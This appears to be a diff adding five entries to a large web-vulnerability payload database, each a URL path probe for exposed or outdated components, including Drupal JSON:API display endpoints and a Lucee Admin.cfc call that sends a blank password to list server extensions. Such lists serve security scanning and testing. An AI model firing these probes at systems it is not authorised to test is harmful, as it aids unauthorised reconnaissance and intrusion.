@@ -30292,5 +30292,60 @@
       "expected_status_code": 200,
       "success_regex": "version|vulnerable"
     }
+  },
+  {
+    "payload_id": "OWP-474966",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/api/rojo",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
+  },
+  {
+    "payload_id": "OWP-474967",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/lucee/Admin.cfc?method=invoke&returnFormat=json&argumentCollection=%7B%22type%22:%22web%22,%22password%22:%22%20%22,%22attributeCollection%22:%7B%22action%22:%22getserverextensions%22,%22returnVariable%22:%22result%22%7D%7D",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
+  },
+  {
+    "payload_id": "OWP-474968",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/api/channels/idsAndNames",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
+  },
+  {
+    "payload_id": "OWP-474969",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/jsonapi/entity_view_display/entity_view_display",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
+  },
+  {
+    "payload_id": "OWP-474970",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/jsonapi/entity_form_display/entity_form_display",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
   }
 ]
